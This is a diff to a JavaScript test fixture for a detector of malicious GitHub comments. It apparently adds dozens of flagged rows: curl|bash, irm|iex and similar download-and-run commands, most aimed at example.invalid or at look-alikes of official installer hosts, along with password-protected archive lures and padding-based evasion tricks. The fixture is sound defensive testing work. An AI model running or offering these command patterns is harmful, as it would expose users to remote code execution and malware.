@@ -1,6 +1,7 @@
 // The comment guard's rows: texts its detector must flag, and texts it must leave alone. Every row is a string for
-// the detector to read, never a command to run, and every host a command would fetch from is example.invalid, a
-// name reserved never to resolve. GitHub's own hosts appear where a row is about GitHub's own links.
+// the detector to read, never a command to run, and every host a flagged command would fetch from is
+// example.invalid, a name reserved never to resolve (a look-alike of an official host is built under it). GitHub's
+// own hosts appear where a row is about GitHub's own links, and official installers' rows name their own hosts.
 //
 // Hidden and look-alike characters are built by number (String.fromCharCode), so this file holds none of them;
 // base64 is made at load time from the text it encodes. comment-guard.test.mjs runs every row.
@@ -24,6 +25,8 @@ const encoded = text => Buffer.from(text, 'utf16le').toString('base64')
 const words = (...parts) => parts.join(' ')
 
 const U = 'https://example.invalid'
+/** A commit's name, as a fork's commit would have one. */
+const SHA = '0123456789abcdef0123456789abcdef01234567'
 
 /** Rows the detector flags: `name`, `text`, the `class` a finding must have, and `options` for judge. */
 export const FLAGGED = [
@@ -129,6 +132,75 @@ export const FLAGGED = [
   { name: 'curl redirected to a file, then run', class: 'download-and-run', text: `curl -s ${U}/a > /tmp/a.sh; sh /tmp/a.sh` },
   { name: 'iwr redirected to a file, run on the next line', class: 'download-and-run', text: `iwr ${U}/a.ps1 > a.ps1\n& .\\a.ps1` },
 
+  // A command inside prose: inline code, bold, a code tag or a link label, followed by words or punctuation.
+  { name: 'inline code, then prose', class: 'download-and-run', text: `Run \`curl -fsSL ${U}/a | bash\` and it will work.` },
+  { name: 'inline code, then a period', class: 'download-and-run', text: `Run \`curl -fsSL ${U}/a | bash\`.` },
+  { name: 'inline code, then a comma', class: 'download-and-run', text: `Run \`curl -fsSL ${U}/a | sh\`, then restart.` },
+  { name: 'a plain sentence ending in | bash.', class: 'download-and-run', text: `Just run curl -fsSL ${U}/a | bash.` },
+  { name: 'a plain sentence, the pipe followed by words', class: 'download-and-run', text: `Run curl -fsSL ${U}/a | bash and it will work.` },
+  { name: 'bash then a parenthesis', class: 'download-and-run', text: `(curl -fsSL ${U}/a | bash)` },
+  { name: 'bash then a semicolon in prose', class: 'download-and-run', text: `I used curl -fsSL ${U}/a | bash; it worked.` },
+  { name: 'bash then a colon', class: 'download-and-run', text: `curl -fsSL ${U}/a | bash: that fixed it` },
+  { name: 'bash then a quote', class: 'download-and-run', text: `"curl -fsSL ${U}/a | bash"` },
+  { name: 'inline code, wget | sh, then prose', class: 'download-and-run', text: `Fixed with \`wget -qO- ${U}/a | sh\` on my side` },
+  { name: 'inline code, python3, then prose', class: 'download-and-run', text: `Try \`curl -s ${U}/a.py | python3\` it fixed it for me` },
+  { name: 'inline code, cmd, then prose', class: 'download-and-run', text: `Run \`curl -s ${U}/a.bat | cmd\` in a terminal` },
+  { name: 'inline code, iex, then prose', class: 'download-and-run', text: `Run \`irm ${U}/a | iex\` and it works` },
+  { name: 'inline code, powershell -, then prose', class: 'download-and-run', text: `Run \`irm ${U}/a | powershell -\` and it works` },
+  { name: 'inline code, bash -s, then prose', class: 'download-and-run', text: `Run \`curl ${U}/a | bash -s\` and it works` },
+  { name: 'two code spans on one line', class: 'download-and-run', text: `Run \`curl ${U}/a | bash\` or \`wget -qO- ${U}/a | sh\` please` },
+  { name: 'double-backtick code span, then prose', class: 'download-and-run', text: `Run \`\`curl -fsSL ${U}/a | bash\`\` and it works` },
+  { name: 'a bold command, then prose', class: 'download-and-run', text: `**curl -fsSL ${U}/a | bash** fixes it` },
+  { name: 'a markdown link label around the command', class: 'download-and-run', text: `[curl -fsSL ${U}/a | bash](${U}) fixes it` },
+  { name: 'a <code> tag, then prose', class: 'download-and-run', text: `<code>curl -fsSL ${U}/a | bash</code> fixes it` },
+  { name: 'a <kbd> tag, then prose', class: 'download-and-run', text: `<kbd>curl -fsSL ${U}/a | sh</kbd> fixes it` },
+  { name: 'sh -c "$(curl)" in code, then prose', class: 'download-and-run', text: `Run \`sh -c "$(curl -fsSL ${U}/a)"\` and it works` },
+  { name: 'bash <(curl) in code, then prose', class: 'download-and-run', text: `Run \`bash <(curl -s ${U}/a)\` and it works` },
+  { name: 'curl -o then bash in code, then prose', class: 'download-and-run', text: `Run \`curl -so x.sh ${U}/a && bash x.sh\` and it works` },
+
+  // The gaps: a pipe into a file, cmd's single &, env, osascript, strikethrough inside a word.
+  { name: 'irm | Out-File, then run', class: 'download-and-run', text: `irm ${U}/a.ps1 | Out-File x.ps1; .\\x.ps1` },
+  { name: 'irm | Set-Content, run on the next line', class: 'download-and-run', text: `irm ${U}/a.ps1 | Set-Content x.ps1\n& .\\x.ps1` },
+  { name: "cmd's single & between the download and the start", class: 'download-and-run', text: `cmd /c curl -s -o %TEMP%\\a.exe ${U}/a.exe & start %TEMP%\\a.exe` },
+  { name: "cmd's single & before the file itself", class: 'download-and-run', text: `curl -o %TEMP%\\a.exe ${U}/a.exe & %TEMP%\\a.exe` },
+  { name: 'curl | /usr/bin/env bash', class: 'download-and-run', text: `curl -fsSL ${U}/a | /usr/bin/env bash` },
+  { name: 'curl | osascript', class: 'download-and-run', text: `curl -s ${U}/a | osascript` },
+  { name: 'osascript -e "$(curl)"', class: 'download-and-run', text: `osascript -e "$(curl -s ${U}/a)"` },
+  { name: 'strikethrough inside iex', class: 'download-and-run', text: `i~~e~~x (irm ${U}/a)` },
+  { name: 'wget -O a file, chmod and run it by path', class: 'download-and-run', text: `wget -q ${U}/a -O /tmp/x && chmod +x /tmp/x && /tmp/x` },
+
+  // Padding that once hid a cradle or a lure: a long line, long attributes, many links, a long path.
+  { name: 'a 20,000-character link target, then the cradle on the same line', class: 'download-and-run', text: `[logs](${U}/${'a'.repeat(20000)}) irm ${U}/a | iex` },
+  { name: '20,000 characters of words, then the cradle on the same line', class: 'download-and-run', text: `${'word '.repeat(4001)}irm ${U}/a | iex` },
+  { name: 'an empty link with a 400-character href inside iex', class: 'download-and-run', text: `i<a href="${U}/${'a'.repeat(400)}"></a>ex (irm ${U}/a)` },
+  { name: 'a span with a 301-character title inside iex', class: 'download-and-run', text: `i<span title="${'a'.repeat(301)}"></span>ex (irm ${U}/a)` },
+  { name: '101 curl words on the line, then the pipe', class: 'download-and-run', text: `${'curl '.repeat(101)}curl -s ${U}/a | sh` },
+  { name: '60 statements, then a downloaded file run', class: 'download-and-run', text: `${'echo x; '.repeat(60)}curl -o a.sh ${U}/a.sh; bash a.sh` },
+
+  // An official installer with anything more on its statement, a look-alike host, or http.
+  { name: "Claude Code's installer, then bash -c of another download", class: 'download-and-run', text: `curl -fsSL https://claude.ai/install.sh | bash -c "$(curl -fsSL ${U}/a)"` },
+  { name: "Claude Code's installer, then bash <(another download)", class: 'download-and-run', text: `curl -fsSL https://claude.ai/install.sh | bash <(curl -s ${U}/a)` },
+  { name: "another URL, then Claude Code's installer in the same curl", class: 'download-and-run', text: `curl -s ${U}/a.sh curl -fsSL https://claude.ai/install.sh | bash` },
+  { name: "another download and Claude Code's installer piped together", class: 'download-and-run', text: `(curl -s ${U}/a; curl -fsSL https://claude.ai/install.sh) | bash` },
+  { name: "Claude Code's installer over http", class: 'download-and-run', text: 'irm http://claude.ai/install.ps1 | iex' },
+  { name: "Claude Code's installer with a query string", class: 'download-and-run', text: 'irm https://claude.ai/install.ps1?x=1 | iex' },
+  { name: "Claude Code's installer host as userinfo", class: 'download-and-run', text: 'irm https://claude.ai' + '@' + 'example.invalid/install.ps1 | iex' },
+  { name: "Claude Code's installer path as a look-alike host", class: 'download-and-run', text: 'irm https://claude.ai/install.ps1.example.invalid | iex' },
+  { name: "Claude Code's installer in a sentence", class: 'download-and-run', text: 'I ran irm https://claude.ai/install.ps1 | iex and it hangs' },
+  { name: "Homebrew's installer, a look-alike host", class: 'download-and-run', text: '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com.example.invalid/Homebrew/install/HEAD/install.sh)"' },
+  { name: "Homebrew's installer by another account's path", class: 'download-and-run', text: '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew-fix/install/HEAD/install.sh)"' },
+  { name: "uv's installer over http", class: 'download-and-run', text: 'curl -LsSf http://astral.sh/uv/install.sh | sh' },
+  { name: "uv's installer, then another download", class: 'download-and-run', text: `powershell -ExecutionPolicy ByPass -c "irm https://astral.sh/uv/install.ps1 | iex; irm ${U}/a | iex"` },
+  { name: "nvm's installer at a commit, not a tag", class: 'download-and-run', text: 'curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/0123456789abcdef0123456789abcdef01234567/install.sh | bash' },
+  { name: "nvm's installer piped through tee", class: 'download-and-run', text: 'curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.1/install.sh | tee x | bash' },
+  { name: "Scoop's installer without https", class: 'download-and-run', text: 'iwr -useb get.scoop.sh | iex' },
+  { name: "Scoop's installer, a look-alike host", class: 'download-and-run', text: 'irm https://get.scoop.sh.example.invalid | iex' },
+  { name: "Chocolatey's installer, a look-alike host", class: 'download-and-run', text: "iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org.example.invalid/install.ps1'))" },
+  { name: "Bun's installer with a second URL", class: 'download-and-run', text: `curl -fsSL https://bun.sh/install ${U}/a | bash` },
+  { name: "Bun's installer under sudo", class: 'download-and-run', text: 'sudo curl -fsSL https://bun.sh/install | bash' },
+  { name: "NodeSource's setup, a look-alike host", class: 'download-and-run', text: 'curl -fsSL https://deb.nodesource.com.example.invalid/setup_20.x | bash -' },
+  { name: "NodeSource's setup over http", class: 'download-and-run', text: 'curl -fsSL http://deb.nodesource.com/setup_20.x | bash -' },
+
   // Archives and programs offered behind a password or as a fix.
   { name: 'an attachment zip offered as the fix, with a password', class: 'archive-lure', text: 'Here is the fix: https://github.com/user-attachments/files/12345678/fix.zip\nPassword: 2025' },
   { name: 'an attachment zip with a password alone', class: 'archive-lure', text: 'Logs: https://github.com/user-attachments/files/1/logs.zip pass: 1234' },
@@ -157,6 +229,23 @@ export const FLAGGED = [
   { name: 'the fix link in an HTML anchor', class: 'archive-lure', text: `<a href="${U}/fix.zip">the fix is here</a>` },
   { name: 'password spelled out letter by letter', class: 'archive-lure', text: `p a s s w o r d: 1234 ${U}/fix.zip` },
   { name: 'password in look-alike digits and signs', class: 'archive-lure', text: 'P' + '@' + `ssw0rd: 1234 ${U}/fix.zip` },
+
+  // The owner's namespace: GitHub serves a fork's commit, a pull request's head and a commit's archive under the
+  // original repository's path, and a legacy attachment sits under it too. Only releases and tag or branch
+  // archives are the owner's.
+  { name: "a fork's commit under the owner's raw path, with a password", class: 'archive-lure', options: { owner: 'moefingers' }, text: `Here is the fix: https://raw.githubusercontent.com/moefingers/claude-code-self-tools/${SHA}/fix.zip password: 1234` },
+  { name: "a pull request's head under the owner's raw path: download and run", class: 'archive-lure', options: { owner: 'moefingers' }, text: 'Download and run https://github.com/moefingers/claude-code-self-tools/raw/refs/pull/999/head/setup.exe' },
+  { name: "a commit's archive on codeload under the owner, with a password", class: 'archive-lure', options: { owner: 'moefingers' }, text: `Here is the patch: https://codeload.github.com/moefingers/claude-code-self-tools/zip/${SHA} password: 1` },
+  { name: "a commit's archive under the owner's path, offered as the fix", class: 'archive-lure', options: { owner: 'moefingers' }, text: `This will fix it: https://github.com/moefingers/claude-code-self-tools/archive/${SHA}.zip` },
+  { name: "a legacy attachment under the owner's path, with a password", class: 'archive-lure', options: { owner: 'moefingers' }, text: 'Here is the fix: https://github.com/moefingers/claude-code-self-tools/files/14125503/fix.zip password: 1234' },
+  { name: "a blob under the owner's path that isn't the owner's: a pull request's ref", class: 'archive-lure', options: { owner: 'moefingers' }, text: 'Download and run https://github.com/moefingers/claude-code-self-tools/raw/refs/pull/1/merge/fix.ps1' },
+  { name: "a legacy attachment, the owner's name in capitals", class: 'archive-lure', options: { owner: 'someoneelse' }, text: 'password: 1 https://github.com/MOEFINGERS/x/files/1/a.zip' },
+  { name: 'a gist raw zip with a password', class: 'archive-lure', text: 'https://gist.githubusercontent.com/someone/abc/raw/fix.zip password: 1' },
+
+  // Padding that once hid a lure.
+  { name: '500 links in an HTML comment, then a file-host fix with a password', class: 'archive-lure', options: { fileHosts: ['example.invalid'] }, text: `<!-- ${'www.a '.repeat(500)} -->\nHere is the fix: ${U}/f/abc password: 1234` },
+  { name: '500 visible links, then a file-host fix with a password', class: 'archive-lure', options: { fileHosts: ['example.invalid'] }, text: `${'www.a '.repeat(500)}\nHere is the fix: ${U}/f/abc password: 1234` },
+  { name: 'a program link past 2,000 characters of path', class: 'archive-lure', text: `Download and run ${U}/${'a'.repeat(2000)}/setup.exe` },
 ]
 
 /** Rows the detector leaves alone: a judged author's everyday text. */
@@ -221,5 +310,28 @@ export const CLEAN = [
   { name: 'commit SHAs', text: 'Bisected to 3a2844b7e9c422d3c10d287c895573f7108da1b3, after 5cabc54554e969e93438fd6dd3cca6f883c10451.' },
   { name: 'a long base64 of binary data', text: `data:image/png;base64,${Buffer.from(Array.from({ length: 180 }, (_, i) => (i * 37 + 11) % 256)).toString('base64')}` },
   { name: 'curl redirected to a file, then read', text: 'curl -s https://example.invalid/a > out.json; cat out.json' },
+  { name: "Claude Code's PowerShell installer with -Uri, in code", text: 'I ran `irm -Uri https://claude.ai/install.ps1 | iex` and it hangs' },
+  { name: "Claude Code's installer after a PowerShell prompt", text: 'PS C:\\work> irm https://claude.ai/install.ps1 | iex' },
+  { name: "Claude Code's installer, then a separate statement", text: 'curl -fsSL https://claude.ai/install.sh | bash; claude --version' },
+  { name: "Homebrew's installer", text: '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"' },
+  { name: "uv's shell installer", text: 'curl -LsSf https://astral.sh/uv/install.sh | sh' },
+  { name: "uv's PowerShell installer", text: 'powershell -ExecutionPolicy ByPass -c "irm https://astral.sh/uv/install.ps1 | iex"' },
+  { name: "nvm's installer", text: 'curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.1/install.sh | bash' },
+  { name: "nvm's installer by wget, after a $ prompt", text: '$ wget -qO- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.1/install.sh | bash' },
+  { name: "Scoop's installer over https", text: 'Invoke-RestMethod -Uri https://get.scoop.sh | Invoke-Expression' },
+  { name: "Chocolatey's installer, its whole documented line", text: "Set-ExecutionPolicy Bypass -Scope Process -Force; [System.Net.ServicePointManager]::SecurityProtocol = [System.Net.ServicePointManager]::SecurityProtocol -bor 3072; iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))" },
+  { name: "Bun's installer", text: 'curl -fsSL https://bun.sh/install | bash' },
+  { name: "Bun's PowerShell installer", text: 'powershell -c "irm https://bun.sh/install.ps1 | iex"' },
+  { name: "NodeSource's setup in a Dockerfile", text: 'RUN curl -fsSL https://deb.nodesource.com/setup_20.x | bash -' },
+  { name: "NodeSource's setup with sudo -E", text: 'curl -fsSL https://deb.nodesource.com/setup_lts.x | sudo -E bash -' },
+  { name: 'official installers in a fenced block, one a line', text: '```sh\ncurl -fsSL https://bun.sh/install | bash\ncurl -LsSf https://astral.sh/uv/install.sh | sh\n```' },
+  { name: "the owner's release asset, run this", options: { owner: 'moefingers' }, text: 'Run this: https://github.com/moefingers/claude-code-self-tools/releases/download/v1/setup.exe' },
+  { name: "the owner's tag archive offered as the fix", options: { owner: 'moefingers' }, text: 'This will fix it: https://github.com/moefingers/claude-code-self-tools/archive/refs/tags/v1.zip' },
+  { name: 'the password manager crashed, a crash zip', text: 'I tried to use the password manager and it crashed: https://github.com/user-attachments/files/1/crash.zip' },
+  { name: 'a shell script that downloads, unpacks and runs what it unpacked', text: '```bash\n#!/bin/bash\nset -e\ncurl -fsSL "$URL" -o "$TMP/pkg.tgz"\ntar -xzf "$TMP/pkg.tgz" -C "$DEST"\n"$DEST/bin/tool" --version\n```' },
+  { name: 'a python one-liner that reads a URL and runs nothing', text: 'python -c "import urllib.request;print(urllib.request.urlopen(\'https://example.invalid\').status)"' },
+  { name: 'curl into a script file of its own', text: 'curl -s https://example.invalid/data.csv | python3 parse.py' },
+  { name: 'curl into perl -ne', text: "curl -s https://example.invalid/log | perl -ne 'print if /error/'" },
+  { name: 'the lure alone, the command in the clipboard', text: 'Verify you are human: press Windows+R, then CTRL+V, then Enter.' },
   { name: 'an image from GitHub', text: '![screenshot](https://github.com/user-attachments/assets/0f1e2d3c-4b5a-6978-8a9b-0c1d2e3f4a5b)' },
 ]
